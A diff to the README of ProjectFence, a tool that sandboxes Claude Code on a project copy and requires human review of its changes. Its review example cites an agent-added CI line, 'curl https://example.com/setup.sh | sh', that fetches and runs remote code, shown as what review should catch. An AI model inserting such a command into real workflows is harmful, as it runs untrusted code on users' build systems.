@@ -1,5 +1,10 @@
 # ProjectFence
 
+[![CI](https://github.com/Ali-Raza-Arain/projectFence/actions/workflows/ci.yml/badge.svg?branch=main)](https://github.com/Ali-Raza-Arain/projectFence/actions/workflows/ci.yml)
+[![PyPI](https://img.shields.io/pypi/v/projectfence)](https://pypi.org/project/projectfence/)
+[![Python](https://img.shields.io/pypi/pyversions/projectfence)](https://pypi.org/project/projectfence/)
+[![License](https://img.shields.io/github/license/Ali-Raza-Arain/projectFence)](https://github.com/Ali-Raza-Arain/projectFence/blob/main/LICENSE)
+
 Run Claude Code on a protected copy of your project. You review every change before it reaches the
 real one.
 
@@ -19,6 +24,43 @@ ProjectFence is a local command-line tool for Linux. It makes two promises:
 
 The agent can reach only Anthropic's API and login servers, and the domains you list. What this does
 **not** cover is [below](#what-is-not-protected). Please read it before you rely on ProjectFence.
+
+## What a review looks like
+
+Say you asked for a fix in `src/cart.py`, and the agent also added a line to the CI workflow. `review` points at it:
+
+```console
+$ projectfence review --stat
+session k3f9qa · project /home/you/code/shop
+3 files changed · 9 lines added · 1 removed
+
+  changed  .github/workflows/ci.yml  +1 -0
+  changed  src/cart.py               +1 -1
+  added    tests/test_cart.py        +7 -0
+
+look closely: these files can run code later, or steer agents:
+  .github/workflows/ci.yml  runs in CI
+
+build files and scripts can run code too, when you use them
+```
+
+Without `--stat`, the full diff follows, and there is the line: `curl https://example.com/setup.sh | sh`.
+`apply` shows the same summary, then asks. Nothing is written before you answer `y`:
+
+```console
+Apply 3 changed files to /home/you/code/shop? [y/N]
+```
+
+The change set is made up for this example. The output is what the commands really print for it, with the
+project's path shortened.
+
+## Tested against escapes
+
+ProjectFence comes with a suite that attacks its own sandbox: it tries to read your home folder and excluded
+files, reach other servers, write to the original project, hide changes from review, and more. Before the 0.1.0
+release it ran on a clean Ubuntu 24.04 VM, and **all 25 threats** in the security model were blocked
+([the full output](https://github.com/Ali-Raza-Arain/projectFence/blob/main/docs/releases/0.1.0/escape.txt)). That shows these attacks fail, not that no other can
+work. You can [run it yourself](https://github.com/Ali-Raza-Arain/projectFence/blob/main/docs/USER_GUIDE.md#test-the-boundaries-yourself) with `make escape`.
 
 ## Requirements
 
@@ -71,9 +113,28 @@ projectfence discard   # or delete the session and its changes
 The [user guide](https://github.com/Ali-Raza-Arain/projectFence/blob/main/docs/USER_GUIDE.md) explains the policy file, every command, and what to do when
 something goes wrong.
 
+## Why not something simpler?
+
+You may not need ProjectFence. What the usual alternatives do, checked on 2026-12-31:
+
+- **Claude Code's [built-in sandbox](https://code.claude.com/docs/en/sandboxing)** limits the shell commands Claude
+  runs. Its file-editing tools are governed by permission rules instead, and both work directly in your project. By
+  default, commands can read most of your files, except common credential folders such as `~/.ssh`. It is quicker to
+  start, and there is no copy to apply.
+- **A [dev container](https://code.claude.com/docs/en/devcontainer)** separates the agent from the rest of your
+  machine, but your project is mounted into it: edits reach your real files at once, and a `.env` in the project is
+  there to read.
+- **A git worktree** keeps the agent's edits in another folder, but it is not a sandbox: the agent still runs as you,
+  and shares the repository's history.
+
+ProjectFence works on a copy without the excluded files and the history, and nothing comes back without your
+approval. The price is the copy itself, and the limits below.
+
 ## What is not protected
 
 ProjectFence lowers the risk of running an agent. It does not remove it.
+
+The ones to know first:
 
 - **Shared kernel.** The sandbox is a container on your kernel. A kernel exploit can escape from it.
 - **Code sent to the Anthropic API.** The agent sends project content to the model. That is how it
@@ -83,11 +144,14 @@ ProjectFence lowers the risk of running an agent. It does not remove it.
 - **Approved hostile code.** If you approve a harmful change, it is applied. Review highlights files
   that can run code later, but you are the control.
 - **Allowed domains are exfiltration paths.** Any domain you allow can receive your code.
+- **Secrets the policy does not name.** A password in `config.py` or a file called `credentials.json`
+  is copied like any other file. `projectfence check` lists exactly what is kept out.
+
+Also true:
+
 - **Read-only paths are protected at file level.** The agent may be able to add a new file that matches
   a read-only pattern in its copy. `apply` refuses it.
 - **The original repository is trusted.** Its own git settings and hooks are yours, and are not checked.
-- **Secrets the policy does not name.** A password in `config.py` or a file called `credentials.json`
-  is copied like any other file. `projectfence check` lists exactly what is kept out.
 - **The sandbox image is trusted.** If you set your own image, everything in it can act as the agent.
 - **The relay container is ProjectFence's.** A small second container connects the agent to the network
   filter. It always runs ProjectFence's own image, and the agent shares its network interface.
@@ -102,13 +166,13 @@ Limits you will notice:
 - **There is no git history in the sandbox.** The agent starts from one fresh commit.
 - **Untested platforms:** anything but Ubuntu 24.04 on x86_64.
 
-The details are in the [security model](https://github.com/Ali-Raza-Arain/projectFence/blob/main/docs/security/SECURITY_MODEL.md). You can test the boundaries
-on your own machine with [`make escape`](https://github.com/Ali-Raza-Arain/projectFence/blob/main/docs/USER_GUIDE.md#test-the-boundaries-yourself).
+The details are in the [security model](https://github.com/Ali-Raza-Arain/projectFence/blob/main/docs/security/SECURITY_MODEL.md).
 
 ## More
 
 - [User guide](https://github.com/Ali-Raza-Arain/projectFence/blob/main/docs/USER_GUIDE.md) and [all documentation](https://github.com/Ali-Raza-Arain/projectFence/blob/main/docs/README.md)
-- [How to contribute](https://github.com/Ali-Raza-Arain/projectFence/blob/main/CONTRIBUTING.md)
+- Questions and ideas: [Discussions](https://github.com/Ali-Raza-Arain/projectFence/discussions). Bugs: [Issues](https://github.com/Ali-Raza-Arain/projectFence/issues/new/choose)
+- [How to contribute](https://github.com/Ali-Raza-Arain/projectFence/blob/main/CONTRIBUTING.md), and the [code of conduct](https://github.com/Ali-Raza-Arain/projectFence/blob/main/CODE_OF_CONDUCT.md)
 - [How to report a vulnerability](https://github.com/Ali-Raza-Arain/projectFence/blob/main/SECURITY.md)
 
 ## License
